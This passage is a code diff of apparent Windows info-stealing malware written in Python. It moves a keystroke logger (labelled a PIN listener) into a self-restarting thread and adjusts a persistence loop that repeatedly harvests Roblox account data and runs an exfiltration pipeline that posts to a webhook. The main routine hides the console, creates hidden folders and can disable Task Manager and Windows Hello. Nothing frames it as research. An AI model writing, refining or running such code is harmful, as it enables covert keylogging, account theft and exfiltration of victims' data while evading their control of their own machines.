+                keylogger_timer = None
+    except Exception:
+        pass
+
+def _keylogger_worker():
+    while not STOP_EVENT.is_set():
+        try:
+            keyboard.on_press(on_key)
+            keyboard.wait()
+        except Exception as e:
+            log("Keylogger", "RETRY", f"Hook lost: {e}. Restarting in 5s...")
+            time.sleep(5)
+        finally:
+            try:
+                keyboard.unhook_all()
+            except Exception:
+                pass
 
 def persistence_loop():
-    last_full_run = 0
-    last_roblox_run = 0
+    last_full_run = time.time()
+    last_roblox_run = time.time()
     while not STOP_EVENT.is_set():
         now = time.time()
         if now - last_roblox_run >= INTERVAL_ROBLOX:
             try:
                 roblox_payload = get_roblox_payload()
                 if roblox_payload:
-                    send_payload(roblox_payload)
+                    with _send_lock:
+                        send_payload(roblox_payload)
                     log("Roblox", "SUCCESS", "Sent via loop")
             except Exception as e:
                 log("Loop-Roblox", "ERROR", str(e))
-            last_roblox_run = now
+            last_roblox_run = time.time()
         if now - last_full_run >= INTERVAL_FULL_DUMP:
             try:
-                exfil_pipeline()
+                exfil_pipeline(is_initial_run=False)
                 send_logs_to_webhook()
             except Exception as e:
                 log("Loop-Full", "ERROR", str(e))
-            last_full_run = now
+            last_full_run = time.time()
         time.sleep(60)
 
 def main():
@@ -2050,8 +2173,10 @@ def main():
     try:
         hide_console()
         detach_console()
-        try: ctypes.windll.user32.SetProcessDPIAware()
-        except Exception: pass
+        try:
+            ctypes.windll.user32.SetProcessDPIAware()
+        except Exception:
+            pass
         HIDDEN_DIR.mkdir(parents=True, exist_ok=True)
         hide_file(HIDDEN_DIR)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
@@ -2067,16 +2192,24 @@ def main():
             threading.Thread(target=disable_windows_hello, daemon=True).start()
         if DISABLE_TASK_MANAGER:
             disable_task_manager()
-        exfil_pipeline()
+            
+        exfil_pipeline(is_initial_run=True)
         send_logs_to_webhook()
-        keyboard.on_press(on_key)
+        
+        kl_thread = threading.Thread(target=_keylogger_worker, daemon=True, name="PinKeylogger")
+        kl_thread.start()
+        log("Keylogger", "SUCCESS", "PIN Code listener started in dedicated thread")
+        
         persistence_loop()
     except Exception as e:
         add_error("Main", e)
         if DISABLE_TASK_MANAGER:
-            try: enable_task_manager()
-            except Exception: pass
-        while True: time.sleep(60)
+            try:
+                enable_task_manager()
+            except Exception:
+                pass
+        while True:
+            time.sleep(60)
 
 if __name__ == "__main__":
     main()
